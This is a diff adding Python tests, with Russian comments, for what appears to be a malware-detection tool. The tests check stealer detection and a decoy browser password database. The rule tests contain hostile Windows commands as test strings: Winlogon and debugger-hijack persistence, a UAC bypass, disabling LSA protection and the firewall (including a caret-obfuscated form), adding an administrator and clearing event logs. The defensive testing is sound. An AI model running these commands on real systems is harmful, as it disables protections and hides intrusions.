+        with open(p, "wb") as f:
+            f.write(b"MZ" + b"\0" * 5000 + pack + b"\0" * 300)
+        check("программа на Python узнаётся", J.frozen(p))
+        _, files, _, notes = P.unpack(p, "app.exe", d)
+        got = {os.path.basename(x) for x in files}
+        check("код на Python достаётся", got == {"entry.bin", "modules.bin"}, f"{got} {notes}")
+        c = J.Case()
+        for x in files:
+            with open(x, "rb") as f:
+                J.python_code(c, f.read(), "app.exe", "entry" in x, False)
+        check("вор на Python пойман по коду", "STEAL_KIT" in c.acts, c.acts)
+    import sqlite3
+    db = sqlite3.connect(":memory:")
+    import random
+    import polygon_pc
+    db.deserialize(dict(polygon_pc._secret("h", random.Random())["browser"])["h/appdata/local/google/chrome/user data/default/login data"])
+    check("приманка с паролями — настоящая база", len(db.execute("SELECT origin_url, username_value, password_value FROM logins").fetchall()) == 4)
+
+
+def rule_tests():
+    """Приёмы из открытого каталога Atomic Red Team: только текст, ничего не запускаем."""
+    def codes(t):
+        c = J.Case()
+        J.judge_text(c, t)
+        return set(c.acts)
+    cv = r"Software\Microsoft\Windows NT\CurrentVersion"
+    for name, text, want in (
+            ("PowerShell по порядку", f'Set-ItemProperty "HKCU:{cv}\\Winlogon\\" "Shell" "explorer.exe, x.exe" -Force', "LOGON"),
+            ("reg add с кавычками", f'reg add "HKLM\\{cv}\\Image File Execution Options\\a.exe" /v Debugger /t REG_SZ /d "c:\\x.exe" /f', "LOGON"),
+            ("переменная", '$p = "HKCU:\\Software\\Classes\\ms-settings\\shell\\open\\command"\nNew-ItemProperty -Path $p -Name "DelegateExecute" -Value ""', "UAC_SKIP"),
+            ("запись из VBS", 'sh.RegWrite "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\\RunAsPPL", 0, "REG_DWORD"', "LOCKS"),
+            ("брандмауэр", "netsh advfirewall set allprofiles state off", "FW_OFF"), ("крышки", "ne^tsh adv^firewall set all^profiles state off", "FW_OFF"),
+            ("учётная запись", "net localgroup administrators bob /add", "NEW_ADMIN"), ("журналы", "wevtutil cl System", "LOG_WIPE")):
+        check(f"правила: {name}", want in codes(text), str(codes(text)))
+    for name, text in (("обычная настройка", f'reg add "HKCU\\Software\\My App" /v Theme /t REG_SZ /d dark /f'), ("имя ПК", "hostname & whoami & systeminfo"),
+                       ("комментарий", "# wevtutil cl System"), ("оболочка по умолчанию", 'reg query "HKLM\\SOFTWARE\\Microsoft" /v Shell'),
+                       ("подпись LSA", r'reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL /t REG_DWORD /d 1 /f')):
+        check(f"правила молчат: {name}", not codes(text), str(codes(text)))
+
+
+def sims(folder):
+    for name, want in SIMS.items():
+        L = []
+        v = P.analyze(os.path.join(folder, name + ".exe"), L.append)[1]
+        check("имитатор " + name, v[0] == want, f"{v} " + " | ".join(L)[-600:])
+
+
+if __name__ == "__main__":
+    review_tests()
+    judge_tests()
+    script_tests()
+    inside_tests()
+    rule_tests()
+    kit_tests()
+    review_tests()
+    speed_tests()
+    report_tests()
+    box_tests()
+    pc_tests()
+    if P.installed() and not P.why_not():
+        small_tests()
+    if "--sims" in sys.argv:
+        sims(sys.argv[sys.argv.index("--sims") + 1])
+    print(f"Полигон: успешно {len(OK)}, ошибок {len(FAIL)}")
+    sys.exit(bool(FAIL))
